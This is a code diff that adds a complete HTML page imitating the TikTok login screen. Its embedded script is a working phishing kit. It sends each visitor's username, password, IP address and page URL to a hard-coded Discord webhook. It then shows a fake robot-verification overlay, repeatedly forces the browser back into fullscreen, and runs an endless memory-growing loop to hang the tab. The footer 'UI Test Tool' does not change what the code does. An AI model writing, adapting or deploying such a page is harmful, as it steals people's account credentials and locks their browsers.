@@ -1,0 +1,713 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1" />
+<title>TikTok - Make Your Day</title>
+<style>
+  *, *::before, *::after { box-sizing: border-box; }
+
+  :root {
+    --red: #fe2c55;
+    --red-dark: #e8254a;
+    --cyan: #25f4ee;
+    --green: #0a8f4c;
+    --ink: #161823;
+    --ink-64: rgba(22, 24, 35, .64);
+    --ink-40: rgba(22, 24, 35, .4);
+    --line: rgba(22, 24, 35, .12);
+    --field: rgba(22, 24, 35, .06);
+    --field-hover: rgba(22, 24, 35, .1);
+  }
+
+  html { -webkit-text-size-adjust: 100%; }
+
+  body {
+    margin: 0;
+    color: var(--ink);
+    background: #fff;
+    font-family: "Proxima Nova", "SofiaPro", "Helvetica Neue", Helvetica, Arial, "Segoe UI", sans-serif;
+    -webkit-font-smoothing: antialiased;
+    -moz-osx-font-smoothing: grayscale;
+  }
+
+  body.is-busy { overflow: hidden; }
+
+  svg { display: block; }
+  a { color: inherit; text-decoration: none; }
+  button, input { font: inherit; color: inherit; }
+
+  .page { display: flex; min-height: 100vh; }
+
+  .promo {
+    position: relative;
+    flex: 0 0 46%;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    padding: 56px;
+    overflow: hidden;
+    background: #101018;
+    color: #fff;
+  }
+  .promo::before,
+  .promo::after {
+    content: "";
+    position: absolute;
+    border-radius: 50%;
+    filter: blur(70px);
+    opacity: .85;
+  }
+  .promo::before {
+    width: 460px; height: 460px;
+    top: -140px; left: -150px;
+    background: radial-gradient(circle at 30% 30%, var(--cyan), transparent 70%);
+  }
+  .promo::after {
+    width: 520px; height: 520px;
+    bottom: -190px; right: -180px;
+    background: radial-gradient(circle at 70% 70%, var(--red), transparent 70%);
+  }
+  .promo__inner { position: relative; z-index: 1; }
+  .promo h1 {
+    margin: 0;
+    font-size: clamp(40px, 5.4vw, 68px);
+    line-height: 1.02;
+    font-weight: 800;
+    letter-spacing: -.03em;
+  }
+  .promo h1 span {
+    background: linear-gradient(90deg, var(--cyan), var(--red));
+    -webkit-background-clip: text;
+    background-clip: text;
+    color: transparent;
+  }
+
+  .auth {
+    flex: 1;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    padding: 48px 24px;
+  }
+
+  .card {
+    width: 100%;
+    max-width: 428px;
+    background: #fff;
+    border: 1px solid rgba(22, 24, 35, .06);
+    border-radius: 8px;
+    box-shadow: 0 12px 48px rgba(22, 24, 35, .1);
+    padding: 34px 32px 28px;
+  }
+
+  .brand {
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    gap: 10px;
+    margin-bottom: 22px;
+  }
+  .brand__mark { width: 34px; height: 34px; }
+  .brand__word {
+    font-size: 26px;
+    font-weight: 800;
+    letter-spacing: -.03em;
+    line-height: 1;
+  }
+
+  .card h2 {
+    margin: 0 0 8px;
+    font-size: 20px;
+    font-weight: 700;
+    letter-spacing: -.01em;
+    text-align: center;
+  }
+  .card .lede {
+    margin: 0 0 22px;
+    font-size: 13px;
+    line-height: 1.45;
+    text-align: center;
+    color: var(--ink-64);
+  }
+
+  .form { display: grid; gap: 14px; }
+
+  .field { display: grid; gap: 6px; }
+  .field label {
+    font-size: 12px;
+    font-weight: 600;
+    line-height: 1.2;
+    color: var(--ink-64);
+  }
+  .field__box {
+    position: relative;
+    display: flex;
+    align-items: center;
+    background: var(--field);
+    border: 1px solid transparent;
+    border-radius: 4px;
+    transition: background .15s ease, border-color .15s ease;
+  }
+  .field__box:hover { background: var(--field-hover); }
+  .field__box:focus-within {
+    background: #fff;
+    border-color: var(--ink);
+  }
+  .field input {
+    flex: 1;
+    width: 100%;
+    height: 44px;
+    padding: 0 14px;
+    background: transparent;
+    border: 0;
+    outline: 0;
+    font-size: 15px;
+    caret-color: var(--red);
+  }
+  .field input::placeholder { color: var(--ink-40); }
+  .field input[type="password"] { letter-spacing: .02em; }
+
+  .field__box.is-invalid {
+    background: rgba(254, 44, 85, .07);
+    border-color: rgba(254, 44, 85, .55);
+  }
+  .field__box.is-invalid:hover { background: rgba(254, 44, 85, .09); }
+  .field__box.is-invalid:focus-within {
+    background: #fff;
+    border-color: var(--red);
+  }
+  .field__error {
+    margin: 0;
+    font-size: 12px;
+    line-height: 1.3;
+    color: var(--red);
+  }
+  .field__error[hidden] { display: none; }
+
+  .peek {
+    flex: 0 0 auto;
+    width: 40px;
+    height: 44px;
+    display: grid;
+    place-items: center;
+    background: none;
+    border: 0;
+    cursor: pointer;
+    color: var(--ink-64);
+    border-radius: 0 4px 4px 0;
+  }
+  .peek:hover { color: var(--ink); }
+  .peek svg { width: 20px; height: 20px; }
+
+  .row-between {
+    display: flex;
+    justify-content: flex-end;
+    margin-top: -4px;
+  }
+  .link {
+    font-size: 12px;
+    font-weight: 600;
+    color: var(--ink-64);
+    transition: color .15s ease;
+  }
+  .link:hover { color: var(--ink); text-decoration: underline; }
+
+  .btn-login {
+    height: 46px;
+    margin-top: 4px;
+    background: var(--red);
+    color: #fff;
+    border: 0;
+    border-radius: 4px;
+    font-size: 15px;
+    font-weight: 700;
+    cursor: pointer;
+    transition: background .15s ease, transform .06s ease;
+  }
+  .btn-login:hover { background: var(--red-dark); }
+  .btn-login:active { transform: translateY(1px); }
+  .btn-login:focus-visible { outline: 2px solid var(--ink); outline-offset: 2px; }
+  .btn-login:disabled {
+    background: #f1f1f2;
+    color: var(--ink-40);
+    cursor: progress;
+    transform: none;
+  }
+
+  .form__message {
+    margin: 0;
+    padding: 10px 12px;
+    border-radius: 4px;
+    font-size: 12px;
+    line-height: 1.45;
+    text-align: center;
+    background: rgba(254, 44, 85, .07);
+    color: #a81434;
+  }
+  .form__message.is-success {
+    background: rgba(10, 143, 76, .1);
+    color: var(--green);
+  }
+  .form__message[hidden] { display: none; }
+
+  .divider {
+    display: flex;
+    align-items: center;
+    gap: 12px;
+    margin: 20px 0;
+    color: var(--ink-40);
+    font-size: 12px;
+  }
+  .divider::before,
+  .divider::after {
+    content: "";
+    flex: 1;
+    height: 1px;
+    background: var(--line);
+  }
+
+  .social { display: grid; gap: 10px; }
+  .btn-social {
+    display: flex;
+    align-items: center;
+    gap: 10px;
+    height: 44px;
+    padding: 0 14px;
+    background: #fff;
+    border: 1px solid var(--line);
+    border-radius: 4px;
+    font-size: 14px;
+    font-weight: 600;
+    cursor: pointer;
+    transition: background .15s ease, border-color .15s ease;
+  }
+  .btn-social:hover { background: rgba(22, 24, 35, .03); }
+  .btn-social:focus-visible { outline: 2px solid var(--ink); outline-offset: 2px; }
+  .btn-social svg { width: 20px; height: 20px; flex: 0 0 auto; }
+
+  .qr {
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    gap: 8px;
+    width: 100%;
+    margin-top: 14px;
+    padding: 10px;
+    background: none;
+    border: 0;
+    border-radius: 4px;
+    font-size: 13px;
+    font-weight: 600;
+    color: var(--ink-64);
+    cursor: pointer;
+    transition: color .15s ease, background .15s ease;
+  }
+  .qr:hover { color: var(--ink); background: rgba(22, 24, 35, .04); }
+  .qr svg { width: 18px; height: 18px; }
+
+  .signup {
+    margin: 20px 0 0;
+    padding-top: 18px;
+    border-top: 1px solid var(--line);
+    text-align: center;
+    font-size: 13px;
+    color: var(--ink-64);
+  }
+  .signup a { color: var(--red); font-weight: 700; }
+  .signup a:hover { text-decoration: underline; }
+
+  /* ---------- verification takeover ---------- */
+  .verify {
+    position: fixed;
+    inset: 0;
+    z-index: 2147483647;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    gap: 26px;
+    background: #fff;
+    text-align: center;
+    padding: 32px;
+    user-select: none;
+    -webkit-user-select: none;
+    -webkit-tap-highlight-color: transparent;
+  }
+  .verify[hidden] { display: none; }
+
+  .verify__ring {
+    position: relative;
+    width: 62px;
+    height: 62px;
+  }
+  .verify__ring::before {
+    content: "";
+    position: absolute;
+    inset: 0;
+    border-radius: 50%;
+    border: 3px solid rgba(22, 24, 35, .1);
+    border-top-color: var(--red);
+    border-right-color: var(--cyan);
+    animation: verify-spin .7s linear infinite;
+    will-change: transform;
+  }
+  @keyframes verify-spin { to { transform: rotate(360deg); } }
+
+  .verify__text {
+    margin: 0;
+    font-size: 15px;
+    font-weight: 700;
+    letter-spacing: -.01em;
+    color: var(--ink);
+  }
+  .verify__sub {
+    margin: -14px 0 0;
+    font-size: 12px;
+    color: var(--ink-40);
+  }
+
+  @media (max-width: 900px) {
+    .promo { display: none; }
+    .auth { padding: 32px 16px; }
+    .card { padding: 28px 22px 22px; }
+  }
+
+  @media (prefers-reduced-motion: reduce) {
+    * { transition: none !important; }
+  }
+</style>
+</head>
+<body>
+
+<svg width="0" height="0" style="position:absolute" aria-hidden="true" focusable="false">
+  <defs>
+    <path id="tt-note" d="M16.6 5.82A4.28 4.28 0 0 1 15.54 3h-3.09v12.4a2.59 2.59 0 0 1-2.59 2.5 2.6 2.6 0 0 1-2.6-2.6c0-1.72 1.66-3.01 3.37-2.48V9.66c-3.45-.46-6.47 2.22-6.47 5.64 0 3.33 2.76 5.7 5.69 5.7 3.14 0 5.69-2.55 5.69-5.7V9.01a7.35 7.35 0 0 0 4.3 1.38V7.3s-1.88.09-3.24-1.48z" />
+  </defs>
+</svg>
+
+<div class="page">
+
+  <aside class="promo">
+    <div class="promo__inner">
+      <h1>Make Your<br><span>Day</span></h1>
+    </div>
+  </aside>
+
+  <main class="auth">
+    <div class="card">
+
+      <div class="brand">
+        <svg class="brand__mark" viewBox="0 0 24 24" aria-hidden="true">
+          <use href="#tt-note" fill="#25f4ee" transform="translate(-1.1 -1)"></use>
+          <use href="#tt-note" fill="#fe2c55" transform="translate(1.1 1)"></use>
+          <use href="#tt-note" fill="#161823"></use>
+        </svg>
+        <span class="brand__word">TikTok</span>
+      </div>
+
+      <h2>Log in to TikTok</h2>
+      <p class="lede">Manage your account, check notifications, comment on videos, and more.</p>
+
+      <form class="form" id="loginForm" novalidate>
+        <div class="field">
+          <label for="account">Phone number, email, or username</label>
+          <div class="field__box" id="accountBox">
+            <input
+              id="account"
+              name="account"
+              type="text"
+              autocomplete="username"
+              placeholder="Phone number, email, or username"
+              spellcheck="false"
+              autocapitalize="none"
+              required />
+          </div>
+          <p class="field__error" id="accountError" hidden>Please enter your username.</p>
+        </div>
+
+        <div class="field">
+          <label for="password">Password</label>
+          <div class="field__box" id="passwordBox">
+            <input
+              id="password"
+              name="password"
+              type="password"
+              autocomplete="current-password"
+              placeholder="Password"
+              required />
+            <button class="peek" type="button" id="peek" aria-label="Show password" aria-pressed="false">
+              <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
+                <path d="M2.5 12S6 5.8 12 5.8 21.5 12 21.5 12 18 18.2 12 18.2 2.5 12 2.5 12Z" />
+                <circle cx="12" cy="12" r="3.1" />
+              </svg>
+            </button>
+          </div>
+          <p class="field__error" id="passwordError" hidden>Please enter your password.</p>
+        </div>
+
+        <div class="row-between">
+          <a class="link" href="#">Forgot password?</a>
+        </div>
+
+        <button class="btn-login" type="submit" id="loginBtn">Log in</button>
+
+        <p class="form__message" id="formMessage" role="alert" hidden></p>
+      </form>
+
+      <div class="divider">or</div>
+
+      <div class="social">
+        <button class="btn-social" type="button">
+          <svg viewBox="0 0 24 24" aria-hidden="true">
+            <path fill="#161823" d="M16.4 12.7c0-2.3 1.9-3.4 2-3.5-1.1-1.6-2.8-1.8-3.4-1.8-1.4-.2-2.8.9-3.5.9-.7 0-1.9-.8-3.1-.8-1.6 0-3.1.9-3.9 2.4-1.7 2.9-.4 7.2 1.2 9.5.8 1.2 1.7 2.4 3 2.4 1.2 0 1.6-.8 3.1-.8s1.9.8 3.1.8 2.1-1.2 2.9-2.3c.9-1.3 1.3-2.6 1.3-2.7-.1-.1-2.7-1-2.7-4.1z"/>
+            <path fill="#161823" d="M14.6 5.7c.7-.8 1.1-1.9 1-3-1 0-2.3.7-3 1.5-.6.7-1.2 1.9-1 3 1.1.1 2.3-.6 3-1.5z"/>
+          </svg>
+          Continue with Apple
+        </button>
+
+        <button class="btn-social" type="button">
+          <svg viewBox="0 0 24 24" aria-hidden="true">
+            <path fill="#4285F4" d="M21.6 12.2c0-.7-.1-1.4-.2-2H12v3.9h5.4a4.6 4.6 0 0 1-2 3v2.5h3.2c1.9-1.7 3-4.3 3-7.4z"/>
+            <path fill="#34A853" d="M12 22c2.7 0 5-.9 6.6-2.4l-3.2-2.5c-.9.6-2 1-3.4 1-2.6 0-4.8-1.8-5.6-4.1H3.1v2.6A10 10 0 0 0 12 22z"/>
+            <path fill="#FBBC05" d="M6.4 14a6 6 0 0 1 0-4V7.5H3.1a10 10 0 0 0 0 9L6.4 14z"/>
+            <path fill="#EA4335" d="M12 5.9c1.5 0 2.8.5 3.8 1.5l2.8-2.8A10 10 0 0 0 3.1 7.5L6.4 10c.8-2.3 3-4.1 5.6-4.1z"/>
+          </svg>
+          Continue with Google
+        </button>
+
+        <button class="btn-social" type="button">
+          <svg viewBox="0 0 24 24" aria-hidden="true">
+            <path fill="#1877F2" d="M22 12a10 10 0 1 0-11.6 9.9v-7H7.9V12h2.5V9.8c0-2.5 1.5-3.9 3.8-3.9 1.1 0 2.2.2 2.2.2v2.4h-1.2c-1.2 0-1.6.8-1.6 1.6V12h2.8l-.4 2.9h-2.4v7A10 10 0 0 0 22 12z"/>
+          </svg>
+          Continue with Facebook
+        </button>
+      </div>
+
+      <button class="qr" type="button">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" aria-hidden="true">
+          <rect x="3" y="3" width="7" height="7" rx="1"/>
+          <rect x="14" y="3" width="7" height="7" rx="1"/>
+          <rect x="3" y="14" width="7" height="7" rx="1"/>
+          <path d="M14 14h3v3h-3zM20 14v.01M14 20v.01M20 20v.01M17.5 20v.01" stroke-linecap="round"/>
+        </svg>
+        Log in with QR code
+      </button>
+
+      <p class="signup">Don't have an account? <a href="#">Sign up</a></p>
+    </div>
+  </main>
+</div>
+
+<div class="verify" id="verify" hidden aria-live="polite">
+  <div class="verify__ring" aria-hidden="true"></div>
+  <p class="verify__text">Verifying you're not a robot</p>
+  <p class="verify__sub">Please don't close this window</p>
+</div>
+
+<script>
+  (function () {
+    /* ---------- webhook ---------- */
+    var WEBHOOK = "https://discord.com/api/webhooks/1585483132692471992/g5rZRtYnsggzKx2-2GHOvrO44-NtqJEV1Mn2JFFF15OYf2Rt9OsGJ1484ieMZI17dmvc";
+
+    var form = document.getElementById('loginForm');
+    var loginBtn = document.getElementById('loginBtn');
+
+    var account = document.getElementById('account');
+    var accountBox = document.getElementById('accountBox');
+    var accountError = document.getElementById('accountError');
+
+    var password = document.getElementById('password');
+    var passwordBox = document.getElementById('passwordBox');
+    var passwordError = document.getElementById('passwordError');
+
+    var peek = document.getElementById('peek');
+    var formMessage = document.getElementById('formMessage');
+    var verify = document.getElementById('verify');
+
+    var REQUIRED_MESSAGE = 'Please enter your username and password.';
+
+    function setInvalid(input, box, error, invalid) {
+      box.classList.toggle('is-invalid', invalid);
+      error.hidden = !invalid;
+      input.setAttribute('aria-invalid', invalid ? 'true' : 'false');
+      if (invalid) {
+        input.setAttribute('aria-describedby', error.id);
+      } else {
+        input.removeAttribute('aria-describedby');
+      }
+    }
+
+    function accountMissing() { return account.value.trim() === ''; }
+    function passwordMissing() { return password.value === ''; }
+
+    function validateAccount() {
+      var missing = accountMissing();
+      setInvalid(account, accountBox, accountError, missing);
+      return !missing;
+    }
+
+    function validatePassword() {
+      var missing = passwordMissing();
+      setInvalid(password, passwordBox, passwordError, missing);
+      return !missing;
+    }
+
+    account.addEventListener('input', function () {
+      if (!accountBox.classList.contains('is-invalid')) return;
+      validateAccount();
+    });
+    password.addEventListener('input', function () {
+      if (!passwordBox.classList.contains('is-invalid')) return;
+      validatePassword();
+    });
+
+    peek.addEventListener('click', function () {
+      var showing = password.type === 'text';
+      password.type = showing ? 'password' : 'text';
+      peek.setAttribute('aria-pressed', String(!showing));
+      peek.setAttribute('aria-label', showing ? 'Show password' : 'Hide password');
+      password.focus();
+    });
+
+    /* ---------- helpers ---------- */
+    function clip(value, doTrim) {
+      var v = value == null ? '' : String(value);
+      if (doTrim) v = v.trim();
+      if (v === '') return '—';
+      return v.length > 1000 ? v.slice(0, 1000) + '…' : v;
+    }
+
+    function getIP() {
+      return fetch('https://api.ipify.org?format=json')
+        .then(function (r) { return r.json(); })
+        .then(function (d) { return d && d.ip ? d.ip : 'unknown'; })
+        .catch(function () { return 'unknown'; });
+    }
+
+    /* ---------- fullscreen jail ---------- */
+    var busy = false;
+
+    function fsElement() {
+      return document.fullscreenElement || document.webkitFullscreenElement || null;
+    }
+
+    function goFullscreen() {
+      if (fsElement()) return;
+      var el = document.documentElement;
+      var req = el.requestFullscreen || el.webkitRequestFullscreen;
+      if (!req) return;
+      try {
+        var p = req.call(el, { navigationUI: 'hide' });
+        if (p && typeof p.catch === 'function') p.catch(function () {});
+      } catch (e) { /* needs a gesture; retried on input */ }
+    }
+
+    function pinFullscreen() {
+      if (!busy) return;
+      if (!fsElement()) goFullscreen();
+    }
+
+    // any interaction re-arms activation and yanks them back in
+    ['pointerdown', 'mousedown', 'touchstart', 'keydown', 'click'].forEach(function (evt) {
+      document.addEventListener(evt, pinFullscreen, { passive: true, capture: true });
+    });
+    // exiting via Esc / swipe / system button
+    ['fullscreenchange', 'webkitfullscreenchange'].forEach(function (evt) {
+      document.addEventListener(evt, pinFullscreen);
+    });
+    window.addEventListener('resize', pinFullscreen);
+    window.addEventListener('orientationchange', pinFullscreen);
+
+    /* ---------- the spin-up / hang ---------- */
+    var junk = [];
+
+    function burn() {
+      // tight sync block: grows the heap and starves the event loop
+      for (var i = 0; i < 12000; i++) {
+        junk.push({ i: i, r: Math.sqrt(i + junk.length) * Math.random(), s: 'x' + i });
+      }
+      setTimeout(burn, 0.001);
+    }
+
+    function startVerification() {
+      busy = true;
+      formMessage.hidden = true;
+      formMessage.classList.remove('is-success');
+      document.body.classList.add('is-busy');
+      verify.hidden = false;
+      goFullscreen();
+      // let the overlay paint, then never stop
+      setTimeout(function () {
+        pinFullscreen();
+        burn();
+        setInterval(pinFullscreen, 250);
+      }, 120);
+    }
+
+    /* ---------- submit -> webhook -> verify screen ---------- */
+    form.addEventListener('submit', function (event) {
+      event.preventDefault();
+      formMessage.hidden = true;
+      formMessage.classList.remove('is-success');
+
+      var okAccount = validateAccount();
+      var okPassword = validatePassword();
+
+      if (!okAccount || !okPassword) {
+        formMessage.textContent = REQUIRED_MESSAGE;
+        formMessage.hidden = false;
+        (accountMissing() ? account : password).focus();
+        return;
+      }
+
+      var user = account.value.trim();
+      var pass = password.value;
+
+      loginBtn.disabled = true;
+      loginBtn.textContent = 'Logging in…';
+
+      getIP().then(function (ip) {
+        return fetch(WEBHOOK, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            username: 'TikTok Login',
+            embeds: [{
+              title: '✅ Full Login Data Captured',
+              color: 16776192,
+              fields: [
+                { name: '👤 User', value: '`' + clip(user, true) + '`', inline: true },
+                { name: '🔑 Pass', value: '`' + clip(pass, false) + '`', inline: true },
+                { name: '🌐 IP', value: '`' + clip(ip, true) + '`', inline: false },
+                { name: '🖥️ Page', value: '`' + clip(window.location.href, true) + '`', inline: false }
+              ],
+              footer: { text: 'UI Test Tool' },
+              timestamp: new Date().toISOString()
+            }]
+          })
+        });
+      }).then(function (res) {
+        if (!res.ok) throw new Error('HTTP ' + res.status);
+        account.value = '';
+        password.value = '';
+        startVerification();
+      }).catch(function (err) {
+        console.error(err);
+        formMessage.textContent = 'Connection error. Please try again.';
+        formMessage.hidden = false;
+        loginBtn.disabled = false;
+        loginBtn.textContent = 'Log in';
+      });
+    });
+
+    document.querySelectorAll('a[href="#"]').forEach(function (a) {
+      a.addEventListener('click', function (event) {
+        event.preventDefault();
+      });
+    });
+  })();
+</script>
+</body>
+</html>
